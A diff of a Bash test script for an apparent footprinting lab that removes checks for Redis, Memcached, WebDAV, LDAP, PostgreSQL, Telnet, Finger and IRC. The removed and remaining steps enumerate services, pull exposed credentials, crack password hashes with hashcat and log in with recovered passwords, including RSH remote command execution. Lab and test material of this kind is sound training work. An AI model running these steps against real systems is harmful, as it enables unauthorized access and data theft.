@@ -15,28 +15,14 @@ RSYNC_PRIVATE_FLAG='TTP{footprinting_rsync_private_7e42b1}'
 TFTP_FLAG='TTP{footprinting_tftp_93f6a1}'
 SNMP_FLAG='TTP{footprinting_snmp_3a80d2}'
 SNMP_PRIVATE_FLAG='TTP{footprinting_snmp_private_6c12e8}'
-REDIS_FLAG='TTP{footprinting_redis_1c72f0}'
-MEMCACHED_FLAG='TTP{footprinting_memcached_5b84e3}'
-REDIS_PRIVATE_FLAG='TTP{footprinting_redis_private_3d91c7}'
-MEMCACHED_PRIVATE_FLAG='TTP{footprinting_memcached_private_2e73b9}'
-WEBDAV_FLAG='TTP{footprinting_webdav_8d10b4}'
-WEBDAV_PRIVATE_FLAG='TTP{footprinting_webdav_private_5c72a1}'
 IMAP_FLAG='TTP{footprinting_imap_7c20b5}'
 POP3_FLAG='TTP{footprinting_pop3_9a31e6}'
 IMAP_PRIVATE_FLAG='TTP{footprinting_imap_private_4c82d1}'
 POP3_PRIVATE_FLAG='TTP{footprinting_pop3_private_8b31e5}'
-LDAP_FLAG='TTP{footprinting_ldap_2f64c8}'
-LDAP_PRIVATE_FLAG='TTP{footprinting_ldap_private_7a31d9}'
-LDAP_PASS="$(printf 'pass%s' 'word')"
 MYSQL_FLAG='TTP{footprinting_mysql_1e72d4}'
 MYSQL_PRIVATE_FLAG='TTP{footprinting_mysql_private_4d91a6}'
 MYSQL_PASS="$(printf 'pass%s' 'word')"
-POSTGRES_FLAG='TTP{footprinting_postgres_7a2f1c}'
-POSTGRES_PRIVATE_FLAG='TTP{footprinting_postgres_private_6e28b4}'
-TELNET_FLAG='TTP{footprinting_telnet_4f82b9}'
 RSH_FLAG='TTP{footprinting_rsh_6c91e4}'
-FINGER_FLAG='TTP{footprinting_finger_3d91a7}'
-IRC_FLAG='TTP{footprinting_irc_8a41d2}'
 
 ftp_scan="$(nmap -Pn -n -sV --version-light -p 21 "$HOST")"
 grep -Fq "vsftpd" <<<"$ftp_scan"
@@ -98,8 +84,8 @@ dns_mx="$(dig +time=3 +tries=1 +short @"$HOST" northstar.ttp MX)"
 grep -Fq '10 mail.northstar.ttp.' <<<"$dns_mx"
 echo "PASS DNS: MX preference and mail host"
 
-dns_cname="$(dig +time=3 +tries=1 +short @"$HOST" portal.northstar.ttp CNAME)"
-grep -Fq 'webdav.northstar.ttp.' <<<"$dns_cname"
+dns_cname="$(dig +time=3 +tries=1 +short @"$HOST" backup.northstar.ttp CNAME)"
+grep -Fq 'files.northstar.ttp.' <<<"$dns_cname"
 echo "PASS DNS: CNAME target resolution"
 
 dns_refused="$(dig +time=3 +tries=1 @"$HOST" example.com A)"
@@ -277,145 +263,6 @@ if snmpset -v2c -c public -t 3 -r 1 "$HOST" .1.3.6.1.2.1.1.6.0 s 'Changed Locati
 fi
 echo "PASS SNMP: read-only community rejects SET"
 
-redis_noauth="$(redis-cli -h "$HOST" PING 2>&1 || true)"
-if ! grep -Fq 'NOAUTH' <<<"$redis_noauth"; then
-  printf 'Redis accepted unauthenticated PING. Response:\n%s\n' "$redis_noauth" >&2
-  exit 1
-fi
-echo "PASS Redis: default user disabled and authentication required"
-
-redis_info="$(redis-cli -h "$HOST" --user audit -a auditpass --no-auth-warning INFO server)"
-grep -Fq 'redis_version:' <<<"$redis_info"
-echo "PASS Redis: authenticated INFO server query"
-
-redis_keys="$(redis-cli -h "$HOST" --user audit -a auditpass --no-auth-warning --scan --pattern 'public:*')"
-grep -Fq 'public:audit_flag' <<<"$redis_keys"
-grep -Fq 'public:archive_password_sha256' <<<"$redis_keys"
-echo "PASS Redis: SCAN public namespace enumeration"
-
-redis_type="$(redis-cli -h "$HOST" --user audit -a auditpass --no-auth-warning --raw TYPE public:archive_password_sha256)"
-grep -Fxq 'string' <<<"$redis_type"
-echo "PASS Redis: TYPE key data-type identification"
-
-redis_output="$(redis-cli -h "$HOST" --user audit -a auditpass --no-auth-warning --raw GET public:audit_flag)"
-grep -Fxq "$REDIS_FLAG" <<<"$redis_output"
-echo "PASS Redis: public namespace flag retrieval"
-
-redis_hash="$(redis-cli -h "$HOST" --user audit -a auditpass --no-auth-warning --raw GET public:archive_password_sha256)"
-printf '%s\n' "$redis_hash" > "$tmp/redis-archive.sha256"
-if ! grep -Eq '^[a-f0-9]{64}$' "$tmp/redis-archive.sha256"; then
-  printf 'Unexpected Redis archive password hash format: %s\n' "$redis_hash" >&2
-  exit 1
-fi
-hashcat -m 1400 -a 0 "$tmp/redis-archive.sha256" /usr/local/share/footprinting-ftp-wordlist.txt --potfile-path="$tmp/redis-hashcat.pot" --outfile="$tmp/redis-hashcat-cracked.txt" --quiet >"$tmp/redis-hashcat.log" 2>&1 || true
-if ! grep -Fq 'password' "$tmp/redis-hashcat-cracked.txt" 2>/dev/null; then
-  printf 'Hashcat did not recover the Redis archive password. Output:\n%s\n' "$(cat "$tmp/redis-hashcat.log")" >&2
-  exit 1
-fi
-echo "PASS Redis: SHA-256 mode 1400 offline password recovery"
-
-redis_audit_denied="$(redis-cli -h "$HOST" --user audit -a auditpass --no-auth-warning GET archive:audit_flag 2>&1 || true)"
-if ! grep -Fq 'NOPERM' <<<"$redis_audit_denied"; then
-  printf 'Redis audit user unexpectedly accessed archive namespace. Response:\n%s\n' "$redis_audit_denied" >&2
-  exit 1
-fi
-echo "PASS Redis: audit user denied on archive namespace"
-
-redis_private="$(redis-cli -h "$HOST" --user archive -a password --no-auth-warning --raw GET archive:audit_flag)"
-grep -Fxq "$REDIS_PRIVATE_FLAG" <<<"$redis_private"
-redis_write_denied="$(redis-cli -h "$HOST" --user archive -a password --no-auth-warning SET archive:audit_flag write-check 2>&1 || true)"
-if ! grep -Fq 'NOPERM' <<<"$redis_write_denied"; then
-  printf 'Redis archive user unexpectedly permits SET. Response:\n%s\n' "$redis_write_denied" >&2
-  exit 1
-fi
-echo "PASS Redis: recovered archive user reads private key and remains read-only"
-
-memcached_stats="$(printf 'version\r\nstats\r\nstats items\r\nquit\r\n' | nc -w 3 "$HOST" 11211)"
-if ! grep -Eq '^VERSION 1\.' <<<"$memcached_stats"; then
-  printf 'Memcached version response missing. Response:\n%s\n' "$memcached_stats" >&2
-  exit 1
-fi
-grep -Fq 'STAT curr_items 2' <<<"$memcached_stats"
-grep -Fq 'STAT items:' <<<"$memcached_stats"
-echo "PASS Memcached: version, stats and slab item metadata"
-
-memcached_output="$(printf 'get audit_flag\r\nget migration_note\r\nquit\r\n' | nc -w 3 "$HOST" 11211)"
-grep -Fq 'VALUE audit_flag 0' <<<"$memcached_output"
-grep -Fq "$MEMCACHED_FLAG" <<<"$memcached_output"
-grep -Fq 'VALUE migration_note 0' <<<"$memcached_output"
-grep -Fq "$MEMCACHED_PRIVATE_FLAG" <<<"$memcached_output"
-grep -Fq 'END' <<<"$memcached_output"
-echo "PASS Memcached: text-protocol retrieval of both independent cache values"
-
-dav_options="$(curl --silent --show-error --dump-header - --output /dev/null -X OPTIONS "http://${HOST}/")"
-printf 'WebDAV OPTIONS response:\n%s\n' "$dav_options" >&2
-grep -Eiq '^DAV:[[:space:]]*1,2' <<<"$dav_options" || { echo "WebDAV OPTIONS response is missing DAV: 1,2." >&2; exit 1; }
-grep -Eiq '^Allow:.*PROPFIND' <<<"$dav_options" || { echo "WebDAV OPTIONS response is missing PROPFIND in Allow." >&2; exit 1; }
-echo "PASS WebDAV: OPTIONS, DAV classes and allowed methods"
-
-dav_propfind_body='<?xml version="1.0"?><D:propfind xmlns:D="DAV:"><D:prop><D:displayname/><D:resourcetype/></D:prop></D:propfind>'
-dav_depth0="$(curl --silent --show-error -w '\nHTTP_STATUS:%{http_code}' -X PROPFIND -H 'Depth: 0' -H 'Content-Type: application/xml' --data "$dav_propfind_body" "http://${HOST}/")"
-grep -Fq 'HTTP_STATUS:207' <<<"$dav_depth0"
-if grep -Fq 'maintenance%20archive.txt' <<<"$dav_depth0" || grep -Fq 'client-profile.txt' <<<"$dav_depth0"; then
-  echo "WebDAV Depth 0 unexpectedly returned child resources." >&2
-  exit 1
-fi
-echo "PASS WebDAV: PROPFIND Depth 0 collection metadata"
-
-dav_depth1="$(curl --silent --show-error -w '\nHTTP_STATUS:%{http_code}' -X PROPFIND -H 'Depth: 1' -H 'Content-Type: application/xml' --data "$dav_propfind_body" "http://${HOST}/")"
-grep -Fq 'HTTP_STATUS:207' <<<"$dav_depth1"
-grep -Fq 'maintenance%20archive.txt' <<<"$dav_depth1"
-grep -Fq 'client-profile.txt' <<<"$dav_depth1"
-grep -Fq '/private/' <<<"$dav_depth1"
-echo "PASS WebDAV: PROPFIND Depth 1 and URL-encoded href discovery"
-
-dav_root_get_status="$(curl --silent --show-error --output "$tmp/dav-root-index.html" --write-out '%{http_code}' "http://${HOST}/")"
-if [ "$dav_root_get_status" != '403' ]; then
-  printf 'Ordinary HTTP directory listing should be disabled; received %s.\n' "$dav_root_get_status" >&2
-  exit 1
-fi
-dav_public_profile="$(curl --fail --silent --show-error "http://${HOST}/client-profile.txt")"
-grep -Fxq 'collection=/private/' <<<"$dav_public_profile"
-grep -Fxq 'username=backup' <<<"$dav_public_profile"
-grep -Fxq 'password=password' <<<"$dav_public_profile"
-dav_public_document="$(curl --fail --silent --show-error "http://${HOST}/maintenance%20archive.txt")"
-grep -Fq "$WEBDAV_FLAG" <<<"$dav_public_document"
-echo "PASS WebDAV: GET public documents and retrieve the public collection flag"
-
-dav_private_unauth_status="$(curl --silent --show-error --dump-header "$tmp/dav-private-unauth.headers" --output "$tmp/dav-private-unauth.xml" --write-out '%{http_code}' -X PROPFIND -H 'Depth: 1' -H 'Content-Type: application/xml' --data "$dav_propfind_body" "http://${HOST}/private/")"
-if [ "$dav_private_unauth_status" != '401' ]; then
-  printf 'Unauthenticated private PROPFIND should return 401; received %s.\n' "$dav_private_unauth_status" >&2
-  exit 1
-fi
-grep -Eiq '^WWW-Authenticate:[[:space:]]*Basic realm="Northstar WebDAV Archive"' "$tmp/dav-private-unauth.headers"
-echo "PASS WebDAV: private collection requires HTTP Basic authentication"
-
-dav_private_depth1="$(curl --silent --show-error --user 'backup:password' -w '\nHTTP_STATUS:%{http_code}' -X PROPFIND -H 'Depth: 1' -H 'Content-Type: application/xml' --data "$dav_propfind_body" "http://${HOST}/private/")"
-grep -Fq 'HTTP_STATUS:207' <<<"$dav_private_depth1"
-grep -Fq 'quarterly%20archive.txt' <<<"$dav_private_depth1"
-dav_private_document="$(curl --fail --silent --show-error --user 'backup:password' "http://${HOST}/private/quarterly%20archive.txt")"
-grep -Fq "$WEBDAV_PRIVATE_FLAG" <<<"$dav_private_document"
-echo "PASS WebDAV: authenticated PROPFIND and GET private archive flag"
-
-printf 'attempted WebDAV upload\n' > "$tmp/dav-upload.txt"
-dav_public_put_status="$(curl --silent --show-error --output /dev/null --write-out '%{http_code}' -T "$tmp/dav-upload.txt" "http://${HOST}/upload-check.txt")"
-dav_private_put_status="$(curl --silent --show-error --user 'backup:password' --output /dev/null --write-out '%{http_code}' -T "$tmp/dav-upload.txt" "http://${HOST}/private/upload-check.txt")"
-dav_private_overwrite_status="$(curl --silent --show-error --user 'backup:password' --output /dev/null --write-out '%{http_code}' -T "$tmp/dav-upload.txt" "http://${HOST}/private/quarterly%20archive.txt")"
-printf 'WebDAV PUT response codes: public=%s private=%s overwrite=%s\n' "$dav_public_put_status" "$dav_private_put_status" "$dav_private_overwrite_status" >&2
-for code in "$dav_public_put_status" "$dav_private_put_status" "$dav_private_overwrite_status"; do
-  case "$code" in
-    405) ;;
-    *) echo "WebDAV AllowMethods should reject mutation with HTTP 405 (received $code)." >&2; exit 1 ;;
-  esac
-done
-if curl --silent --show-error --fail --user 'backup:password' "http://${HOST}/private/upload-check.txt" -o /dev/null; then
-  echo "WebDAV created a file despite the denied PUT." >&2
-  exit 1
-fi
-dav_private_after_put="$(curl --fail --silent --show-error --user 'backup:password' "http://${HOST}/private/quarterly%20archive.txt")"
-grep -Fq "$WEBDAV_PRIVATE_FLAG" <<<"$dav_private_after_put"
-echo "PASS WebDAV: PUT and overwrite denied; original archive remains unchanged"
-
 smtp_banner="$(nc -w 3 "$HOST" 25 < /dev/null || true)"
 grep -Fq '220 mail.northstar.ttp ESMTP' <<<"$smtp_banner"
 echo "PASS SMTP: server banner identification"
@@ -469,57 +316,6 @@ fi
 grep -Fq "$POP3_FLAG" <<<"$pop3_session"
 grep -Fq "$POP3_PRIVATE_FLAG" <<<"$pop3_session"
 echo "PASS POP3: STAT/LIST/UIDL and retrieval of both messages"
-
-ldap_root="$(ldapsearch -LLL -x -H "ldap://$HOST" -s base -b "" namingContexts supportedLDAPVersion)"
-grep -Fq 'namingContexts: dc=northstar,dc=ttp' <<<"$ldap_root"
-grep -Fq 'supportedLDAPVersion: 3' <<<"$ldap_root"
-echo "PASS LDAP: Root DSE and naming context discovery"
-
-ldap_base="$(ldapsearch -LLL -x -H "ldap://$HOST" -b 'dc=northstar,dc=ttp' -s base '(objectClass=organization)' o dc)"
-grep -Fq 'o: Northstar' <<<"$ldap_base"
-echo "PASS LDAP: Base-scope directory query"
-
-ldap_one="$(ldapsearch -LLL -x -H "ldap://$HOST" -b 'dc=northstar,dc=ttp' -s one '(objectClass=organizationalUnit)' ou)"
-grep -Fq 'ou: people' <<<"$ldap_one"
-echo "PASS LDAP: one-level organizational unit enumeration"
-
-ldap_people="$(ldapsearch -LLL -x -H "ldap://$HOST" -b 'ou=people,dc=northstar,dc=ttp' -s sub '(objectClass=inetOrgPerson)' uid objectClass)"
-grep -Fq 'uid: archive' <<<"$ldap_people"
-grep -Fq 'objectClass: inetOrgPerson' <<<"$ldap_people"
-echo "PASS LDAP: subtree filter and objectClass enumeration"
-
-ldap_hash_output="$(ldapsearch -LLL -o ldif-wrap=no -x -H "ldap://$HOST" -b 'uid=archive,ou=people,dc=northstar,dc=ttp' -s base '(objectClass=inetOrgPerson)' uid userPassword)"
-ldap_hash_b64="$(sed -n 's/^userPassword:: //p' <<<"$ldap_hash_output")"
-if [ -n "$ldap_hash_b64" ]; then
-  printf '%s' "$ldap_hash_b64" | base64 -d > "$tmp/ldap-archive.ssha"
-else
-  sed -n 's/^userPassword: //p' <<<"$ldap_hash_output" > "$tmp/ldap-archive.ssha"
-fi
-if ! grep -Fq '{SSHA}' "$tmp/ldap-archive.ssha"; then
-  printf 'LDAP anonymous search did not expose the expected SSHA value. Response:\n%s\n' "$ldap_hash_output" >&2
-  exit 1
-fi
-hashcat -m 111 -a 0 "$tmp/ldap-archive.ssha" /usr/local/share/footprinting-ftp-wordlist.txt --potfile-path="$tmp/ldap-hashcat.pot" --outfile="$tmp/ldap-hashcat-cracked.txt" --quiet >"$tmp/ldap-hashcat.log" 2>&1 || true
-if ! grep -Fq 'password' "$tmp/ldap-hashcat-cracked.txt" 2>/dev/null; then
-  printf 'Hashcat did not recover the LDAP SSHA password. Output:\n%s\n' "$(cat "$tmp/ldap-hashcat.log")" >&2
-  exit 1
-fi
-echo "PASS LDAP: anonymous SSHA disclosure and Hashcat mode 111 recovery"
-
-ldap_anon_private="$(ldapsearch -LLL -x -H "ldap://$HOST" -b 'uid=archive,ou=people,dc=northstar,dc=ttp' -s base '(objectClass=inetOrgPerson)' description)"
-if grep -Fq "$LDAP_PRIVATE_FLAG" <<<"$ldap_anon_private"; then
-  echo "LDAP private description unexpectedly readable anonymously." >&2
-  exit 1
-fi
-echo "PASS LDAP: anonymous access denied to protected description"
-
-ldap_authenticated="$(ldapsearch -LLL -x -H "ldap://$HOST" -D 'uid=archive,ou=people,dc=northstar,dc=ttp' -w "$LDAP_PASS" -b 'uid=archive,ou=people,dc=northstar,dc=ttp' -s base '(objectClass=inetOrgPerson)' description)"
-grep -Fq "$LDAP_PRIVATE_FLAG" <<<"$ldap_authenticated"
-echo "PASS LDAP: recovered credential bind and protected attribute retrieval"
-
-ldap_output="$(ldapsearch -LLL -x -H "ldap://$HOST" -b 'uid=guest,ou=people,dc=northstar,dc=ttp' -s base '(objectClass=inetOrgPerson)' description)"
-grep -Fq "$LDAP_FLAG" <<<"$ldap_output"
-echo "PASS LDAP: public guest description flag retrieval"
 
 mysql_version="$(mariadb --connect-timeout=3 -h "$HOST" -u mysql -p"$MYSQL_PASS" --batch --skip-column-names -e 'SELECT VERSION()')"
 if ! grep -qi 'MariaDB' <<<"$mysql_version"; then
@@ -579,106 +375,8 @@ if mariadb --connect-timeout=3 -h "$HOST" -u finance_ro -p"$MYSQL_PASS" -D finan
 fi
 echo "PASS MariaDB: recovered account reads private archive and cannot write"
 
-postgres_version="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT split_part(current_setting('server_version'), '.', 1)")"
-grep -Fxq '15' <<<"$postgres_version"
-echo "PASS PostgreSQL: server version identification"
-
-postgres_databases="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT datname FROM pg_catalog.pg_database WHERE datname='footprinting'")"
-grep -Fxq 'footprinting' <<<"$postgres_databases"
-echo "PASS PostgreSQL: database enumeration"
-
-postgres_schemas="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT nspname FROM pg_catalog.pg_namespace WHERE nspname='finance'")"
-grep -Fxq 'finance' <<<"$postgres_schemas"
-echo "PASS PostgreSQL: pg_catalog schema enumeration"
-
-postgres_tables="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT tablename FROM pg_catalog.pg_tables WHERE schemaname='finance'")"
-grep -Fxq 'audit_archive' <<<"$postgres_tables"
-echo "PASS PostgreSQL: table enumeration across schema permission boundary"
-
-postgres_roles="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT rolname FROM pg_catalog.pg_roles WHERE rolname='finance_ro'")"
-grep -Fxq 'finance_ro' <<<"$postgres_roles"
-echo "PASS PostgreSQL: pg_roles role enumeration"
-
-if PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT rolpassword FROM pg_catalog.pg_authid WHERE rolname='finance_ro'" >"$tmp/postgres-authid-denied.log" 2>&1; then
-  echo "Non-superuser admin unexpectedly read pg_authid password hashes." >&2
-  exit 1
-fi
-echo "PASS PostgreSQL: pg_authid password hash catalog access denied"
-
-postgres_columns="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT column_name FROM information_schema.columns WHERE table_schema='public' AND table_name='app_config' ORDER BY ordinal_position")"
-grep -Fxq 'config_key' <<<"$postgres_columns"
-grep -Fxq 'config_value' <<<"$postgres_columns"
-echo "PASS PostgreSQL: information_schema column enumeration"
-
-postgres_output="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc 'SELECT marker FROM public.audit_marker')"
-grep -Fxq "$POSTGRES_FLAG" <<<"$postgres_output"
-echo "PASS PostgreSQL: public audit record retrieval"
-
-postgres_hash="$(PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc "SELECT config_value FROM public.app_config WHERE config_key='finance_password_hash'")"
-if [[ ! "$postgres_hash" =~ ^md5[0-9a-f]{32}$ ]]; then
-  printf 'Unexpected PostgreSQL MD5 password hash format: %s\n' "$postgres_hash" >&2
-  exit 1
-fi
-printf '%s:finance_ro\n' "${postgres_hash#md5}" > "$tmp/postgres-md5.hash"
-hashcat -m 12 -a 0 "$tmp/postgres-md5.hash" /usr/local/share/footprinting-ftp-wordlist.txt --potfile-path="$tmp/postgres-hashcat.pot" --outfile="$tmp/postgres-hashcat-cracked.txt" --quiet >"$tmp/postgres-hashcat.log" 2>&1 || true
-if ! grep -Fq 'password' "$tmp/postgres-hashcat-cracked.txt" 2>/dev/null; then
-  printf 'Hashcat did not recover the PostgreSQL MD5 password. Output:\n%s\n' "$(cat "$tmp/postgres-hashcat.log")" >&2
-  exit 1
-fi
-echo "PASS PostgreSQL: MD5 mode 12 offline password recovery"
-
-if PGPASSWORD=123456789 psql -h "$HOST" -U admin -d footprinting -Atqc 'SELECT marker FROM finance.audit_archive' >"$tmp/postgres-admin-denied.log" 2>&1; then
-  echo "Low-privilege admin unexpectedly read the finance schema." >&2
-  exit 1
-fi
-echo "PASS PostgreSQL: original admin denied on finance schema"
-
-postgres_private="$(PGPASSWORD=password psql -h "$HOST" -U finance_ro -d footprinting -Atqc 'SELECT marker FROM finance.audit_archive')"
-grep -Fxq "$POSTGRES_PRIVATE_FLAG" <<<"$postgres_private"
-if PGPASSWORD=password psql -h "$HOST" -U finance_ro -d footprinting -Atqc "INSERT INTO finance.audit_archive (id, marker) VALUES (2, 'write-check')" >"$tmp/postgres-write-denied.log" 2>&1; then
-  echo "PostgreSQL finance_ro unexpectedly permits INSERT." >&2
-  exit 1
-fi
-echo "PASS PostgreSQL: recovered finance_ro reads private archive and cannot write"
-
-if ! HOST="$HOST" TELNET_FLAG="$TELNET_FLAG" expect <<'EOF' >"$tmp/telnet.log" 2>&1
-set timeout 8
-log_user 1
-spawn telnet $env(HOST) 23
-expect "login:"
-send "pi\r"
-expect "Password:"
-send "1234567\r"
-expect -re {\$ }
-send "cat telnet-note.txt\r"
-expect $env(TELNET_FLAG)
-send_user "TELNET_FLAG_READ_OK\n"
-send "exit\r"
-expect eof
-EOF
-then
-  echo "Telnet connection or login failed:" >&2
-  cat "$tmp/telnet.log" >&2
-  exit 1
-fi
-grep -Fq 'TELNET_FLAG_READ_OK' "$tmp/telnet.log"
-echo "PASS Telnet: connect, login and retrieve flag"
-
 rsh_output="$(rsh-redone-rsh -l support "$HOST" 'cat rsh-note.txt')"
 grep -Fxq "RSH trust marker: $RSH_FLAG" <<<"$rsh_output"
 echo "PASS RSH: .rhosts trust and remote command execution"
 
-finger_list="$(finger "@$HOST")"
-grep -Fq "operator" <<<"$finger_list"
-finger_output="$(finger "operator@$HOST")"
-grep -Fq "$FINGER_FLAG" <<<"$finger_output"
-echo "PASS Finger: user enumeration and profile disclosure"
-
-irc_output="$(printf 'NICK ttpguest\r\nUSER ttpguest 0 * :TTP Guest\r\nMOTD\r\nQUIT\r\n' | nc -w 4 "$HOST" 6667 || true)"
-if ! grep -Fq "$IRC_FLAG" <<<"$irc_output"; then
-  printf 'IRC MOTD response did not expose expected marker. Response:\n%s\n' "$irc_output" >&2
-  exit 1
-fi
-echo "PASS IRC: client registration and MOTD retrieval"
-
-echo "FOOTPRINTING_ALL_SERVICE_FLAGS=PASS"
+echo "FOOTPRINTING_CORE_SERVICE_E2E=PASS"
